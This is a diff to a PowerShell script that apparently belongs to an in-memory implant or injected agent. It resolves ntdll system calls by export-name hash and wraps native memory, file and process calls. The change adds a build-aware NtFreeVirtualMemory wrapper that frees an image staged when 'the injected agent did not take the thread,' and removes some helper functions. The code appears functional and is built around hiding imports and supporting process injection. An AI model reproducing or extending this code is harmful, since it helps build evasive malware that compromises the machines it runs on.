@@ -74,14 +74,6 @@
         return $p
     }
     function MemFree([IntPtr]$p) { $null = CallStatic $marshal 'FreeHGlobal' @([IntPtr]$p) }
-    # A UTF-16LE buffer (NUL-terminated) in unmanaged memory; returns its address.
-    function MemWStr([string]$s) {
-        $b = U16 $s
-        $p = MemAlloc ($b.Length + 2)
-        MemWrBytes $p 0 $b
-        MemWr16 $p $b.Length 0
-        return $p
-    }
 
     # ── emitted delegate types ──
     # Signature grammar: '<ret>|<params>' with codes  p IntPtr · i int32 · u uint32 ·
@@ -296,9 +288,7 @@
         return $true
     }
     # [system call] wrappers shared by several layers -----------------------------
-    function Nt-Ok($st) { return ([int]$st -ge 0) }
     function New-Iosb { return ,(New-Object 'byte[]' (2 * $ptrSize)) }
-    function Iosb-Status([byte[]]$iosb) { return [int]([BitConverter]::ToInt32($iosb, 0)) }
     # IO_STATUS_BLOCK is 16 bytes on x64 (NTSTATUS padded to a pointer) and 8 on x86:
     # Information always sits at the pointer width, and is pointer sized.
     function Iosb-Info([byte[]]$iosb) {
@@ -306,24 +296,28 @@
         return [uint32](RdU32 $iosb 4)
     }
     function Nt-Close([IntPtr]$h) { if ($h -ne [IntPtr]::Zero -and $h -ne [IntPtr](-1)) { $null = Nc $K.close @([IntPtr]$h) } }
-    # Commit + reserve (MEM_COMMIT|MEM_RESERVE = 0x3000), page-aligned by the kernel.
-    function Nt-Alloc([uint64]$size, [uint32]$prot) {
-        $base = New-Object 'byte[]' $ptrSize
-        $sz = New-Object 'byte[]' $ptrSize
-        CopyBytes (U64Bytes $size) 0 $sz 0 $ptrSize
-        $st = [int](Nc $K.avm @([IntPtr](-1), [byte[]]$base, [IntPtr]::Zero, [byte[]]$sz, [uint32]12288, [uint32]$prot))
-        if ($st -lt 0) { return [IntPtr]::Zero }
-        return (RdPtr $base 0)
-    }
+    # Releases a block NtAllocateVirtualMemory committed (MEM_RELEASE, so the size is 0):
+    # the image a native upgrade staged when the injected agent did not take the thread.
+    # Returns the NTSTATUS. NtFreeVirtualMemory lost its ZeroBits parameter in Windows 11 24H2
+    # (build 26100): the build picks the arity, and a failed first arity is retried as the
+    # other one - the wrong arity answers an error and touches nothing.
     function Nt-Free([IntPtr]$p) {
-        $base = New-Object 'byte[]' $ptrSize
-        $sz = New-Object 'byte[]' $ptrSize
-        CopyBytes (U64Bytes (PtrToU64 $p)) 0 $base 0 $ptrSize
-        $null = Nc $K.avm @([IntPtr](-1), [byte[]]$base, [IntPtr]::Zero, [byte[]]$sz, [uint32]32768, [uint32]0)
+        $st = -1
+        $modernFirst = (MemRdU16 $script:peb (Off-Peb 288 172)) -ge 26100
+        foreach ($modern in @($modernFirst, (-not $modernFirst))) {
+            $base = New-Object 'byte[]' $ptrSize
+            $sz = New-Object 'byte[]' $ptrSize
+            CopyBytes (U64Bytes (PtrToU64 $p)) 0 $base 0 $ptrSize
+            if ($modern) { $st = [int](Nc $K.fvm4 @([IntPtr](-1), [byte[]]$base, [byte[]]$sz, [uint32]32768)) }
+            else { $st = [int](Nc $K.fvm5 @([IntPtr](-1), [byte[]]$base, [IntPtr]::Zero, [byte[]]$sz, [uint32]32768)) }
+            if ($st -ge 0) { return $st }
+        }
+        return $st
     }
     # Binds every ntdll export the agent uses. Alias → export name (the number is the
     # export-name hash, seed 77777):
-    #   close NtClose · avm NtAllocateVirtualMemory · qip NtQueryInformationProcess ·
+    #   close NtClose · avm NtAllocateVirtualMemory · fvm4 / fvm5 NtFreeVirtualMemory ·
+    #   qip NtQueryInformationProcess · qvm NtQueryVirtualMemory ·
     #   qsi NtQuerySystemInformation · cev NtCreateEvent · wfs NtWaitForSingleObject ·
     #   dio NtDeviceIoControlFile · crf NtCreateFile · opf NtOpenFile ·
     #   qdf NtQueryDirectoryFile · rdf NtReadFile · wrf NtWriteFile · qif NtQueryInformationFile ·
@@ -338,6 +332,9 @@
     function Init-Ntbind {
         $K.close = BindNt 164389865 'i|p'
         $K.avm = BindNt 109203000 'i|p,b,p,b,u,u'
+        # the same export under both arities: without ZeroBits (24H2 and newer) and with it
+        $K.fvm4 = BindNt 5412181 'i|p,b,b,u'
+        $K.fvm5 = BindNt 5412181 'i|p,b,p,b,u'
         $K.qvm = BindNt 4077560105 'i|p,p,i,b,u,p'
         $K.qip = BindNt 1440052750 'i|p,i,b,u,p'
         $K.qsi = BindNt 1788049396 'i|i,b,u,p'
